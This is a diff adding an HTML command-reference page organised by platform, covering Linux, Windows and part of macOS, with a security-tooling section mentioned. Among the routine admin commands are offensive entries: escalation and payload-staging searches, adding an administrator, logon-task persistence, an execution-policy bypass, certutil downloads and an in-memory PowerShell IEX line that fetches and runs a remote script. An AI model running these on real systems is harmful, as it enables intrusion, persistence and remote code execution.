@@ -1,0 +1,1036 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Commands and languages, by platform</title>
+<meta name="description" content="Command and language reference split by operating system, plus security tooling with Windows and Linux defence for each.">
+<style id="css">
+  :root{
+    --bg:#f4f7fb; --panel:#fff; --ink:#0a2340; --ink2:#3b5876; --muted:#6d86a4;
+    --line:#dce6f2; --line2:#c3d6ea; --blue:#1d4ed8; --blt:#e8effc; --navy:#0b2440;
+    --code:#eef4fd; --good:#12703a; --goodbg:#f2faf5; --goodln:#a7d7b7;
+    --warn:#9c5506; --warnbg:#fdf8f0; --warnln:#e7cda1;
+  }
+  *{box-sizing:border-box;}
+  html{scroll-behavior:smooth; scroll-padding-top:78px;}
+  body{margin:0;background:var(--bg);color:var(--ink);font:15px/1.6 Inter,-apple-system,BlinkMacSystemFont,"Segoe UI",sans-serif;-webkit-font-smoothing:antialiased;}
+  a{color:var(--blue);}
+  .mono{font-family:ui-monospace,SFMono-Regular,Menlo,monospace;}
+
+  .top{background:var(--navy);color:#fff;position:sticky;top:0;z-index:40;}
+  .top .in{max-width:1120px;margin:0 auto;padding:11px 20px;display:flex;align-items:center;gap:14px;}
+  .brand{display:flex;align-items:center;gap:8px;font-weight:600;font-size:14px;letter-spacing:-.01em;}
+  .brand svg{color:#8fb4ff;}
+  .top .sp{flex:1;}
+  .srch{position:relative;flex:0 1 340px;}
+  .srch input{width:100%;padding:7px 10px 7px 30px;border-radius:7px;border:1px solid #2c4a70;
+    background:#122f52;color:#fff;font:13px Inter,sans-serif;outline:none;}
+  .srch input::placeholder{color:#8ba5c8;}
+  .srch input:focus{border-color:#5b8bd8;background:#16375e;}
+  .srch svg{position:absolute;left:9px;top:8px;color:#8ba5c8;}
+  .cnt{font-size:11.5px;color:#9db6d6;min-width:56px;text-align:right;}
+
+  .shell{max-width:1120px;margin:0 auto;display:grid;grid-template-columns:186px minmax(0,1fr);gap:26px;padding:22px 20px 60px;align-items:start;}
+  nav.side{position:sticky;top:66px;font-size:12.5px;}
+  nav.side .grp{font-size:9.5px;text-transform:uppercase;letter-spacing:.12em;color:var(--muted);margin:16px 0 6px;font-weight:600;}
+  nav.side .grp:first-child{margin-top:0;}
+  nav.side a{display:flex;justify-content:space-between;gap:6px;padding:4px 8px;border-radius:5px;
+    color:var(--ink2);text-decoration:none;border-left:2px solid transparent;}
+  nav.side a:hover{background:var(--blt);color:var(--blue);}
+  nav.side a.act{background:var(--blt);color:var(--blue);border-left-color:var(--blue);font-weight:500;}
+  nav.side a span{color:#9db2cb;font-variant-numeric:tabular-nums;font-size:10.5px;}
+  nav.side .disc{margin-top:16px;font-size:10.5px;line-height:1.5;color:var(--muted);border-top:1px solid var(--line);padding-top:10px;}
+
+  main{min-width:0;}
+  .intro h1{font-size:27px;line-height:1.15;margin:0 0 8px;font-weight:600;letter-spacing:-.02em;}
+  .intro p{font-size:13.5px;color:var(--ink2);margin:0 0 22px;max-width:60ch;}
+
+  section{margin-bottom:44px;scroll-margin-top:78px;}
+  .sh{border-bottom:2px solid var(--line);padding-bottom:9px;margin-bottom:14px;display:flex;align-items:baseline;gap:10px;}
+  .sh .n{font-size:11px;font-weight:600;color:var(--blue);letter-spacing:.1em;}
+  .sh h2{font-size:20px;font-weight:600;margin:0;letter-spacing:-.01em;}
+  .sh .os{font-size:10px;text-transform:uppercase;letter-spacing:.1em;border:1px solid var(--line2);
+    color:var(--muted);border-radius:3px;padding:1px 6px;margin-left:auto;}
+  .lead{font-size:12.5px;color:var(--muted);margin:-6px 0 14px;max-width:64ch;}
+
+  h3.sub2{font-size:11px;text-transform:uppercase;letter-spacing:.11em;color:var(--blue);
+    margin:20px 0 8px;font-weight:600;padding-bottom:4px;border-bottom:1px solid #e8eff9;}
+  h3.sub2:first-of-type{margin-top:4px;}
+
+  .grid{display:grid;grid-template-columns:repeat(auto-fill,minmax(214px,1fr));gap:8px;}
+  .c{background:var(--panel);border:1px solid var(--line);border-radius:8px;padding:10px 12px;text-align:left;
+    font:inherit;color:var(--ink);cursor:pointer;transition:.14s;position:relative;overflow:hidden;}
+  .c:hover{transform:translateY(-2px);border-color:#a9c4e6;box-shadow:0 6px 16px -11px #0b244055;}
+  .c::before{content:"";position:absolute;inset:0 auto 0 0;width:2px;background:var(--blue);opacity:0;transition:.14s;}
+  .c:hover::before{opacity:1;}
+  .c b{display:block;font-size:12.5px;font-weight:600;margin-bottom:2px;line-height:1.35;}
+  .c small{font-size:11px;color:var(--ink2);line-height:1.45;display:block;}
+  .c code{display:block;margin-top:7px;font:11px ui-monospace,Menlo,monospace;background:var(--code);
+    border:1px solid #dbe8f9;border-radius:4px;padding:4px 6px;color:#0f3559;white-space:nowrap;overflow:hidden;text-overflow:ellipsis;}
+  .badge{display:inline-block;font-size:9px;letter-spacing:.06em;text-transform:uppercase;
+    border-radius:3px;padding:1px 5px;margin-top:7px;font-weight:600;border:1px solid;}
+  .badge.both{color:var(--good);border-color:var(--goodln);background:var(--goodbg);}
+  .badge.only{color:var(--muted);border-color:var(--line2);background:#f7fafd;}
+  .badge.tool{color:var(--blue);border-color:#c4d9f3;background:var(--blt);}
+
+  .scrim{position:fixed;inset:0;background:#0a234066;opacity:0;pointer-events:none;transition:.22s;z-index:60;}
+  .scrim.on{opacity:1;pointer-events:auto;}
+  .dw{position:fixed;top:0;right:0;bottom:0;width:min(600px,96vw);background:var(--panel);z-index:70;
+    transform:translateX(100%);transition:transform .32s cubic-bezier(.22,.61,.36,1);overflow-y:auto;
+    border-left:1px solid var(--line);box-shadow:-24px 0 50px -34px #0b244066;}
+  .dw.on{transform:none;}
+  .dh{padding:16px 20px 13px;border-bottom:1px solid var(--line);display:flex;gap:10px;align-items:flex-start;position:sticky;top:0;background:var(--panel);z-index:2;}
+  .dh h2{font-size:18px;font-weight:600;margin:0;flex:1;line-height:1.25;}
+  .x{width:27px;height:27px;border-radius:6px;border:1px solid var(--line2);background:#f5f9fd;
+    color:var(--ink2);cursor:pointer;font-size:14px;line-height:1;flex:0 0 auto;}
+  .x:hover{background:var(--blt);color:var(--blue);}
+  .db{padding:16px 20px 34px;}
+  .bl{margin-bottom:15px;}
+  .bl h4{font-size:9.5px;text-transform:uppercase;letter-spacing:.11em;color:var(--blue);margin:0 0 4px;font-weight:600;}
+  .bl p{margin:0;font-size:13px;color:var(--ink2);line-height:1.62;}
+  .bl ul{margin:0;padding-left:16px;}
+  .bl li{font-size:13px;color:var(--ink2);line-height:1.58;margin-bottom:2px;}
+  .bl.box{border-radius:0 6px 6px 0;padding:8px 11px;}
+  .bl.g{background:var(--goodbg);border-left:3px solid var(--goodln);}
+  .bl.g h4{color:var(--good);}
+  .bl.w{background:var(--warnbg);border-left:3px solid var(--warnln);}
+  .bl.w h4{color:var(--warn);}
+  .duo{display:grid;grid-template-columns:1fr 1fr;gap:9px;margin-bottom:15px;}
+  .duo .bl{margin:0;}
+  pre{margin:0;background:var(--code);border:1px solid #d8e6f8;border-radius:6px;padding:9px 11px;overflow-x:auto;}
+  pre code{font:12px ui-monospace,Menlo,monospace;color:#0f3559;line-height:1.6;white-space:pre-wrap;word-break:break-word;}
+  .cp{font:11px Inter,sans-serif;padding:3px 9px;border-radius:4px;border:1px solid #c9dcf5;background:var(--blt);color:var(--blue);cursor:pointer;margin-bottom:5px;}
+  .cp:hover{background:#dae9fc;}
+  .cp.ok{background:var(--goodbg);border-color:var(--goodln);color:var(--good);}
+  .disc{border:1px solid #e4d4b7;background:#fdfaf3;border-radius:7px;padding:11px 13px;margin-top:16px;}
+  .disc h4{color:var(--warn);font-size:9.5px;text-transform:uppercase;letter-spacing:.1em;margin:0 0 4px;font-weight:600;}
+  .disc p{margin:0;font-size:11.5px;line-height:1.6;color:#6c5429;}
+
+  footer{background:var(--navy);color:#b9cdee;padding:34px 20px 26px;margin-top:20px;}
+  footer .in{max-width:1120px;margin:0 auto;display:grid;grid-template-columns:1.5fr 1fr;gap:26px;}
+  footer h3{color:#fff;font-size:13px;font-weight:500;margin:0 0 8px;}
+  footer p{font-size:12px;line-height:1.6;margin:0 0 8px;max-width:46ch;}
+  footer a{color:#8fb4ff;}
+  footer ul{list-style:none;padding:0;margin:0;font-size:12px;}
+  footer li{margin-bottom:5px;}
+  .legal{grid-column:1/-1;border-top:1px solid #ffffff1c;padding-top:14px;margin-top:4px;
+    font-size:11px;color:#8ea9cd;display:flex;gap:14px;flex-wrap:wrap;justify-content:space-between;}
+  .toast{position:fixed;left:50%;bottom:20px;transform:translate(-50%,12px);background:var(--navy);color:#fff;
+    font-size:12px;padding:8px 15px;border-radius:18px;opacity:0;pointer-events:none;transition:.2s;z-index:90;}
+  .toast.on{opacity:1;transform:translate(-50%,0);}
+
+  @media(max-width:640px){
+    .shell{grid-template-columns:1fr;gap:0;padding:16px 14px 40px;}
+    nav.side{position:static;display:flex;gap:6px;overflow-x:auto;padding-bottom:12px;margin-bottom:8px;border-bottom:1px solid var(--line);}
+    nav.side .grp{display:none;} nav.side .disc{display:none;}
+    nav.side a{flex:0 0 auto;border-left:0;border-bottom:2px solid transparent;padding:5px 10px;white-space:nowrap;}
+    nav.side a.act{border-bottom-color:var(--blue);}
+    nav.side a span{display:none;}
+    .srch{flex:1;} .cnt{display:none;}
+    .duo{grid-template-columns:1fr;}
+    footer .in{grid-template-columns:1fr;}
+  }
+</style>
+</head>
+<body>
+
+<div class="top">
+  <div class="in">
+    <div class="brand">
+      <svg width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M12 3 4 6v6c0 5 3.5 8 8 9 4.5-1 8-4 8-9V6l-8-3Z"/><path d="m9 12 2 2 4-4"/></svg>
+      the reference
+    </div>
+    <div class="sp"></div>
+    <div class="srch">
+      <svg width="14" height="14" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round"><circle cx="11" cy="11" r="7"/><path d="m20 20-3.5-3.5"/></svg>
+      <input id="q" type="text" placeholder="Filter all tracks…" autocomplete="off" spellcheck="false">
+    </div>
+    <span class="cnt" id="cnt"></span>
+  </div>
+</div>
+
+<div class="shell">
+  <nav class="side" id="side">
+    <div class="grp">Systems</div>
+    <a href="#linux">Linux <span id="n-linux"></span></a>
+    <a href="#windows">Windows <span id="n-windows"></span></a>
+    <a href="#apple">macOS &amp; BSD <span id="n-apple"></span></a>
+    <a href="#other">Other platforms <span id="n-other"></span></a>
+    <div class="grp">Languages</div>
+    <a href="#cross">Cross-platform <span id="n-cross"></span></a>
+    <a href="#esoteric">Esoteric <span id="n-esoteric"></span></a>
+    <div class="grp">Security</div>
+    <a href="#tools">Tooling <span id="n-tools"></span></a>
+    <div class="disc">Every tool entry carries separate Windows and Linux defence sections.</div>
+  </nav>
+
+  <main>
+    <div class="intro">
+      <h1>Commands and languages, separated by platform.</h1>
+      <p>Each operating system is its own track, so nothing bleeds into anything else. Where something genuinely behaves the same everywhere, it lives once in cross-platform with a note saying so instead of being duplicated three times.</p>
+    </div>
+    <div id="out"></div>
+  </main>
+</div>
+
+<footer>
+  <div class="in">
+    <div>
+      <h3>One file, no dependencies</h3>
+      <p>Save this page as <span class="mono">index.html</span>, push it to a repo, switch on GitHub Pages and it is live. No build step, no external requests, and search keeps working offline.</p>
+      <p>If you host it, keep the disclaimer intact.</p>
+      <button class="cp" id="copysrc" type="button" style="margin-top:6px">copy full page source</button>
+    </div>
+    <div>
+      <h3>Deeper sources</h3>
+      <ul>
+        <li><a href="https://gtfobins.github.io/" target="_blank" rel="noopener">GTFOBins</a> · <a href="https://lolbas-project.github.io/" target="_blank" rel="noopener">LOLBAS</a></li>
+        <li><a href="https://book.hacktricks.wiki/en/index.html" target="_blank" rel="noopener">HackTricks</a> · <a href="https://attack.mitre.org/" target="_blank" rel="noopener">MITRE ATT&amp;CK</a></li>
+        <li><a href="https://www.exploit-db.com/" target="_blank" rel="noopener">Exploit-DB</a> · <a href="https://ss64.com/" target="_blank" rel="noopener">SS64</a></li>
+      </ul>
+    </div>
+    <div class="legal"><span>Verify flags before trusting them.</span><span>Static build · no tracking</span></div>
+  </div>
+</footer>
+
+<div class="scrim" id="scrim"></div>
+<aside class="dw" id="dw" role="dialog" aria-modal="true"></aside>
+<div class="toast" id="toast"></div>
+
+<script id="js">
+const D=[
+{id:"linux",n:"Linux",os:"GNU userland",lead:"Command reference for Debian, RHEL, Alpine and friends. Items marked cross-platform behave identically on macOS.",groups:[
+ {t:"Files & navigation",i:[
+  ["Print working directory","Absolute path of the shell — confirm before anything destructive.","pwd","only"],
+  ["List with detail","Permissions, owner, size, mtime, hidden entries.","ls -la","only"],
+  ["Tree view","Two levels, no noise.","tree -L 2","only"],
+  ["Identify a file","Magic bytes, not the extension.","file x.bin","both"],
+  ["Full metadata","Inode, link count, timestamps.","stat f","both"],
+  ["Find SUID binaries","The primary local escalation hunt.","find / -perm -4000 -type f 2>/dev/null","both"],
+  ["Find writable directories","Where a payload can be staged.","find / -writable -type d 2>/dev/null","only"],
+  ["Recently modified configs","Deployment and drift detection.","find / -name '*.conf' -newermt '-7 days'","both"],
+  ["Locate an indexed file","Needs updatedb to be current.","locate nmap","both"],
+  ["Resolve which binary runs","Path resolution order matters.","which python3","both"],
+  ["Disk usage","Per top-level directory.","du -sh /*","both"],
+  ["Disk free","Filesystem capacity.","df -h","both"],
+  ["Symlink","Relative or absolute target.","ln -s /etc/passwd l","both"],
+  ["Recursive copy","Structure preserved.","cp -r a/ b/","both"],
+  ["Nested directory","Parents included.","mkdir -p a/b/c","both"],
+  ["Recursive delete","No confirmation.","rm -rf dir/","both"],
+  ["Temp directory","Randomised, safe staging.","mktemp -d","both"]
+ ]},
+ {t:"Text processing",i:[
+  ["Read with control characters","Reveals CRLF and hidden bytes.","cat -A f","both"],
+  ["Page a growing log","Follow mode, no truncation.","less +F /var/log/syslog","both"],
+  ["First and last lines","Headers, then live tail.","head -20 f; tail -f f","both"],
+  ["Count lines","Size check before parsing.","wc -l f","both"],
+  ["Sort and dedupe","Collapses a host list.","sort -u h.txt","both"],
+  ["Count duplicates","Frequency per unique line.","sort h.txt | uniq -c","both"],
+  ["Extract a field","Colon-delimited, field one.","cut -d: -f1 /etc/passwd","both"],
+  ["Case transform","Lowercase to uppercase.","tr 'a-z' 'A-Z' < f","both"],
+  ["Recursive grep","Case-insensitive across a tree.","grep -rin 'password' /var/www","both"],
+  ["Invert match","Drop comments and blanks.","grep -v '^#' cfg","both"],
+  ["Regex extract","PCRE, pulls every IPv4.","grep -oP '\\d+(\\.\\d+){3}' log","only"],
+  ["awk field print","Column extraction.","awk -F: '{print $1}' /etc/passwd","both"],
+  ["sed in-place replace","Global substitution.","sed -i 's/a/b/g' f","both"],
+  ["Diff two files","Line-by-line change.","diff a b","both"],
+  ["Tee","Write and display at once.","cmd | tee out.txt","both"],
+  ["Batch a command","One invocation per line.","cat h.txt | xargs -I{} ping -c1 {}","both"],
+  ["Printable strings","Minimum eight characters.","strings -n 8 bin","both"],
+  ["Hex dump","Offsets and bytes.","xxd f | head","both"],
+  ["Base64 decode","Reverse an encoding.","base64 -d b.txt","both"],
+  ["Query JSON","Field extraction.","curl -s u | jq -r '.name'","both"]
+ ]},
+ {t:"Permissions & identity",i:[
+  ["Numeric mode","Owner rwx, group rx, others rx.","chmod 755 s.sh","both"],
+  ["SUID bit","Runs as the file owner.","chmod u+s /tmp/s","both"],
+  ["Change owner","User and group together.","chown www-data:www-data f","both"],
+  ["Default creation mask","What new files inherit.","umask 022","both"],
+  ["Read ACLs","Grants beyond mode bits.","getfacl f","only"],
+  ["Grant an ACL","One user, read-write.","setfacl -m u:bob:rw f","only"],
+  ["Sudo rights","First escalation check.","sudo -l","both"],
+  ["Sudo to root","Interactive login shell.","sudo -i","both"],
+  ["Switch user","Loads their environment.","su - postgres","both"],
+  ["Identity","User, groups, IDs.","id; whoami","both"],
+  ["File capabilities","Survive without SUID.","getcap -r / 2>/dev/null","only"],
+  ["Immutable flag","Even root must clear it.","chattr +i f","only"],
+  ["List attributes","Current extended flags.","lsattr f","only"]
+ ]},
+ {t:"Processes & services",i:[
+  ["Process tree","Every user, parent chain.","ps auxf","both"],
+  ["Live monitor","Sort by resident memory.","top -o %MEM","both"],
+  ["Force kill","SIGKILL a stuck PID.","kill -9 1234","both"],
+  ["Kill by name","Matches command line.","pkill -f nc","both"],
+  ["Detach from terminal","Survives logout.","nohup ./s & disown","both"],
+  ["Cap runtime","Kills a fuzzer after 30s.","timeout 30 ./f","both"],
+  ["Poll a command","Refresh every second.","watch -n1 'ss -tulpn'","both"],
+  ["Service state","Active, enabled, recent logs.","systemctl status ssh","only"],
+  ["Follow a unit log","Live journal for one service.","journalctl -u ssh -f","only"],
+  ["Kernel ring buffer","Boot and hardware events.","dmesg -T | tail","only"],
+  ["Follow auth log","Logins, sudo, failures.","tail -f /var/log/auth.log","only"],
+  ["Login history","Who, from where.","last; w","both"],
+  ["List crontab","Scheduled jobs.","crontab -l","both"],
+  ["Cron directories","Often weakly permissioned.","ls -la /etc/cron.*","only"],
+  ["Open files by process","Sockets and handles.","lsof -p 1234","both"]
+ ]},
+ {t:"Networking",i:[
+  ["Interface summary","Addresses and state.","ip -br a","only"],
+  ["Routing table","Gateway routes.","ip r","only"],
+  ["Neighbour cache","MAC to IP.","ip neigh","only"],
+  ["Listening sockets","Ports with owning process.","ss -tulpn","only"],
+  ["Ping","Four packets.","ping -c4 10.0.0.1","both"],
+  ["Trace path","Numeric hops.","traceroute -n t","both"],
+  ["DNS query","A record only.","dig +short t A","both"],
+  ["Zone transfer","Full DNS map if allowed.","dig AXFR @ns.t t","both"],
+  ["Registration data","Registrar and dates.","whois t.com","both"],
+  ["Response headers","Server banner and stack.","curl -sI http://t","both"],
+  ["POST a form","URL-encoded body.","curl -X POST -d 'a=b' http://t","both"],
+  ["Listener","Verbose, no DNS.","nc -lvnp 4444","both"],
+  ["SSH with key","Explicit identity file.","ssh -i id_rsa u@t","both"],
+  ["Local port forward","Reach a remote-only port.","ssh -L 8080:127.0.0.1:80 u@t","both"],
+  ["Copy over SSH","Recursive transfer.","scp -r d/ u@t:/tmp","both"],
+  ["Capture traffic","Port 80 to a pcap.","tcpdump -i eth0 -w c.pcap 'port 80'","both"],
+  ["Firewall rules","Numeric listing.","iptables -L -n -v","only"],
+  ["nftables ruleset","Current configuration.","nft list ruleset","only"]
+ ]},
+ {t:"Storage & packages",i:[
+  ["Create tarball","Compress a directory.","tar -czvf o.tgz d/","both"],
+  ["Extract tarball","Into a target.","tar -xzvf i.tgz -C /tmp","both"],
+  ["Image a disk","Raw, progress shown.","dd if=/dev/sda of=i.dd bs=4M status=progress","both"],
+  ["Partition table","Every attached disk.","fdisk -l","only"],
+  ["Mount read-only","Forensically safe.","mount -o ro i.dd /mnt/x","both"],
+  ["Update indexes","Then upgrade everything.","apt update && apt full-upgrade -y","only"],
+  ["Install a package","Non-interactive.","apt install -y nmap","only"],
+  ["Install a local deb","From file.","dpkg -i t.deb","only"],
+  ["Clone a repo","From source.","git clone https://g/x","both"],
+  ["Hash a file","SHA-256 digest.","sha256sum f","both"],
+  ["Kernel and distro","Version strings.","uname -a; cat /etc/os-release","only"]
+ ]},
+ {t:"Languages used here",i:[
+  ["Bash","POSIX shell scripting, pipelines, job control.","#!/bin/bash\necho \"hi\" >&2","both","The shell this platform is built around."],
+  ["C","Systems work, manual memory, the kernel ABI.","#include <stdio.h>\nint main(void){ puts(\"hi\"); return 0; }","both","Compile with gcc or clang; both ship with the toolchain."],
+  ["Perl","Regex-heavy text munging and one-liners.","perl -e 'print \"hi\\n\"'","both","Still the fastest way to mangle text in a pipeline."],
+  ["awk","Field-oriented reporting over structured text.","awk -F: '{print $1}' /etc/passwd","both","Part of POSIX, present everywhere."],
+  ["sed","Stream editing by regular expression.","sed 's/old/new/g' f","both","POSIX standard."],
+  ["Makefile","Build targets and dependencies.","all:\n\t@echo hi","both","Tab-indented rules; spaces break it."],
+  ["Python","Glue code, tooling, quick parsers.","print(\"hi\")","both","Present by default on nearly every distro."],
+  ["Lua","Small embeddable scripting, config and plugins.","print(\"hi\")","both","Common in nginx and game engines."],
+  ["Tcl","Everything is a string; expect and EDA tooling.","puts \"hi\"","both","Ships with expect."],
+  ["Go","Static binaries, no runtime dependency.","package main\nimport \"fmt\"\nfunc main(){ fmt.Println(\"hi\") }","both","Cross-compiles with GOOS set."],
+  ["Rust","Memory safety without a collector.","fn main(){ println!(\"hi\"); }","both","cargo build for local targets."]
+ ]}
+]},
+
+{id:"windows",n:"Windows",os:"CMD · PowerShell",lead:"Two shells, kept apart: the legacy command prompt and the object pipeline. PowerShell equivalents sit alongside each CMD entry.",groups:[
+ {t:"CMD — files",i:[
+  ["List directory","Attributes and timestamps included.","dir /a","only"],
+  ["Recursive name search","Full paths, no content.","dir /s /b *.log","only"],
+  ["Copy tree","Recursive, creates target.","xcopy /E /I src dst","only"],
+  ["Move","Overwrite without prompt.","move /Y a b","only"],
+  ["Delete tree","Recursive, forced.","rmdir /s /q d","only"],
+  ["Read a file","Whole content.","type f","only"],
+  ["Grep equivalent","Recursive, case-insensitive.","findstr /S /I /N \"err\" *","only"],
+  ["Locate a binary","Resolution path.","where python","only"],
+  ["Attributes","Read-only and hidden bits.","attrib +R f","only"],
+  ["Permissions","Grant read-execute.","icacls f /grant user:RX","only"],
+  ["Take ownership","Admin required.","takeown /f f /r","only"]
+ ]},
+ {t:"CMD — system",i:[
+  ["Process list","Verbose, with owners.","tasklist /v","only"],
+  ["Kill by name","Force.","taskkill /IM nc.exe /F","only"],
+  ["System information","Build, patches, hardware.","systeminfo","only"],
+  ["Installed hotfixes","Update list.","wmic qfe list brief","only"],
+  ["Identity and privileges","SIDs and token rights.","whoami /all","only"],
+  ["Service query","State of one service.","sc query ssh","only"],
+  ["Service control","Stop a service.","sc stop ssh","only"],
+  ["Scheduled tasks","Full listing.","schtasks /query /fo LIST /v","only"],
+  ["Registry read","Query a value.","reg query HKLM\\Software /v X","only"],
+  ["Registry write","Add a string value.","reg add HKLM\\S /v X /t REG_SZ /d y","only"],
+  ["Startup entries","Autorun inventory.","wmic startup get caption,command","only"],
+  ["Event log query","Last fifty security events.","wevtutil qe Security /c:50 /f:text","only"],
+  ["Disk check","Scan and repair.","chkdsk C: /f","only"],
+  ["System file check","Repair protected files.","sfc /scannow","only"],
+  ["Shutdown","Restart with delay.","shutdown /r /t 30","only"]
+ ]},
+ {t:"CMD — network",i:[
+  ["Adapter configuration","Full detail per interface.","ipconfig /all","only"],
+  ["Flush resolver cache","Clear DNS.","ipconfig /flushdns","only"],
+  ["Routes","Print the table.","route print","only"],
+  ["ARP table","Neighbour cache.","arp -a","only"],
+  ["Open ports","With owning PID.","netstat -ano","only"],
+  ["Trace route","Numeric, no resolution.","tracert -d t","only"],
+  ["DNS lookup","Query a record.","nslookup t","only"],
+  ["Firewall state","All profiles.","netsh advfirewall show allprofiles","only"],
+  ["Open a port","Inbound allow rule.","netsh advfirewall firewall add rule name=X dir=in action=allow protocol=TCP localport=8080","only"],
+  ["Local users","Enumerate accounts.","net user","only"],
+  ["Add a user","With password.","net user bob P@ss /add","only"],
+  ["Add to administrators","Elevate an account.","net localgroup administrators bob /add","only"],
+  ["List shares","Local SMB shares.","net share","only"],
+  ["Map a drive","Persistent mount.","net use Z: \\\\srv\\share /persistent:yes","only"],
+  ["Remote shell","One-shot on a host.","winrs -r:t cmd","only"],
+  ["Download a file","To disk.","certutil -urlcache -f http://t/x.exe x.exe","only"],
+  ["File hash","SHA-256.","certutil -hashfile f SHA256","only"]
+ ]},
+ {t:"PowerShell — files",i:[
+  ["List directory","Force shows hidden.","Get-ChildItem -Force","both"],
+  ["Recursive search","By name filter.","Get-ChildItem -Recurse -Filter *.log","both"],
+  ["Copy item","Recursive.","Copy-Item -Recurse src dst","both"],
+  ["Remove item","Recursive and forced.","Remove-Item -Recurse -Force d","both"],
+  ["Read content","Whole file.","Get-Content f","both"],
+  ["Tail a log","Follow, last 20.","Get-Content f -Wait -Tail 20","both"],
+  ["Grep equivalent","Pattern match in files.","Select-String -Path * -Pattern err","both"],
+  ["Command lookup","Where it resolves from.","Get-Command python","both"],
+  ["File hash","SHA-256.","Get-FileHash f -Algorithm SHA256","both"],
+  ["Archive","Compress a folder.","Compress-Archive d o.zip","both"],
+  ["Extract archive","Unpack.","Expand-Archive o.zip -DestinationPath .","both"]
+ ]},
+ {t:"PowerShell — system",i:[
+  ["Processes","Name and ID.","Get-Process | Select Name,Id","both"],
+  ["Stop process","Forced by name.","Stop-Process -Name nc -Force","both"],
+  ["Services","Enumerate state.","Get-Service","both"],
+  ["Start service","Bring one up.","Start-Service spooler","both"],
+  ["Scheduled tasks","List all.","Get-ScheduledTask","both"],
+  ["Create a logon task","Persistence.","Register-ScheduledTask -TaskName U -Trigger (New-ScheduledTaskTrigger -AtLogOn)","both"],
+  ["Registry read","Property value.","Get-ItemProperty HKLM:\\Software","both"],
+  ["Registry write","Set a value.","Set-ItemProperty HKLM:\\S -Name X -Value y","both"],
+  ["CIM query","Process list via WMI bridge.","Get-CimInstance Win32_Process","both"],
+  ["Hotfix list","Installed updates.","Get-HotFix","both"],
+  ["Volume info","Free space per volume.","Get-Volume","both"],
+  ["Event log","Last fifty security events.","Get-WinEvent -LogName Security -MaxEvents 50","both"],
+  ["Elevated shell","UAC prompt.","Start-Process pwsh -Verb RunAs","both"],
+  ["Execution policy","Bypass for this process.","Set-ExecutionPolicy -Scope Process Bypass","both"],
+  ["Remote session","Interactive to a host.","Enter-PSSession -ComputerName t","both"],
+  ["Remote command","One-shot.","Invoke-Command -ComputerName t -ScriptBlock { whoami }","both"],
+  ["Local users","Enumerate.","Get-LocalUser","both"],
+  ["Add group member","Elevate.","Add-LocalGroupMember -Group Administrators -Member bob","both"],
+  ["Domain users","Needs RSAT.","Get-ADUser -Filter *","only"],
+  ["Group membership","Of an account.","Get-ADPrincipalGroupMembership bob","only"],
+  ["Resultant policy","What applies here.","Get-GPResultantSetOfPolicy","only"]
+ ]},
+ {t:"PowerShell — network",i:[
+  ["IP configuration","Per adapter.","Get-NetIPConfiguration","both"],
+  ["Clear DNS cache","Flush.","Clear-DnsClientCache","both"],
+  ["Routes","Current table.","Get-NetRoute","both"],
+  ["Neighbours","ARP equivalent.","Get-NetNeighbor","both"],
+  ["TCP connections","With owning process.","Get-NetTCPConnection","both"],
+  ["Port test","Reachability.","Test-NetConnection t -Port 443","both"],
+  ["Firewall profiles","State per profile.","Get-NetFirewallProfile","both"],
+  ["New firewall rule","Allow inbound 8080.","New-NetFirewallRule -DisplayName X -Direction Inbound -LocalPort 8080 -Protocol TCP -Action Allow","both"],
+  ["SMB shares","Local.","Get-SmbShare","both"],
+  ["Download a file","To disk.","Invoke-WebRequest http://t/x.exe -OutFile x.exe","both"],
+  ["In-memory script","No disk write.","powershell -nop -c \"IEX(New-Object Net.WebClient).DownloadString('http://t/a.ps1')\"","both"],
+  ["Base64 decode","Reverse an encoding.","[Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($s))","both"]
+ ]},
+ {t:"Languages used here",i:[
+  ["PowerShell","Object pipelines over .NET; admin automation.","Write-Output \"hi\"","both","Pipelines pass objects, not text — the main mental shift."],
+  ["Batch","Legacy CMD scripting, %var% expansion.","@echo off\necho hi","only","No real error handling; prefer PowerShell for anything new."],
+  ["C#","Modern OO with LINQ and async; the .NET default.","Console.WriteLine(\"hi\");","both","dotnet run for a quick project."],
+  ["VB.NET","Verbose BASIC dialect on .NET.","Console.WriteLine(\"hi\")","both","Common in older enterprise code."],
+  ["F#","Functional-first .NET with pipelines.","printfn \"hi\"","both","Same runtime, very different idiom."],
+  ["VBA","Macro language inside Office documents.","MsgBox \"hi\"","only","Macro-enabled files are a delivery vector; sign them."],
+  ["VBScript","Classic Windows host scripting, near end of life.","WScript.Echo \"hi\"","only","Deprecated; still present on older builds."],
+  ["JScript","Microsoft's ECMAScript dialect for WSH.","WScript.Echo(\"hi\")","only","Same host as VBScript."],
+  ["AutoHotkey","Desktop automation and hotkeys.","MsgBox, hi","only","Compiles to an exe; often flagged by AV."],
+  ["AutoIt","Window automation, historically favoured by malware.","MsgBox(0,\"\",\"hi\")","only","Distinct from AHK despite the overlap."],
+  ["Delphi / Object Pascal","Native Windows app development.","begin Writeln('hi') end.","both","Free Pascal for a cross-platform compiler."],
+  ["MSBuild XML","Project and build definition format.","<Target Name=\"B\"><Message Text=\"hi\"/></Target>","both","Targets can execute tasks, so treat it as code."]
+ ]}
+]},
+
+{id:"apple",n:"macOS & BSD",os:"Darwin · FreeBSD · OpenBSD",lead:"Apple's userland plus the BSDs. macOS shares most POSIX commands with Linux, so only the differences and additions appear here.",groups:[
+ {t:"macOS system",i:[
+  ["OS version","Product and build.","sw_vers","only"],
+  ["Hardware profile","Full system report.","system_profiler SPHardwareDataType","only"],
+  ["Extended attributes","List xattrs on a file.","ls -la@ f","only"],
+  ["Set an xattr","Arbitrary metadata.","xattr -w com.x.y z f","only"],
+  ["File flags","Immutable and append-only.","chflags uchg f","only"],
+  ["Launch daemons","Load a plist service.","launchctl load /Library/LaunchDaemons/x.plist","only"],
+  ["List launch agents","Everything loaded.","launchctl list","only"],
+  ["Read a preference","Domain key.","defaults read com.apple.dock","only"],
+  ["Write a preference","Set a value.","defaults write com.apple.dock autohide -bool true","only"],
+  ["Installed packages","Receipts list.","pkgutil --pkgs","only"],
+  ["Mount an image","Attach a dmg.","hdiutil attach x.dmg","only"],
+  ["Disk information","Volumes and health.","diskutil list","only"],
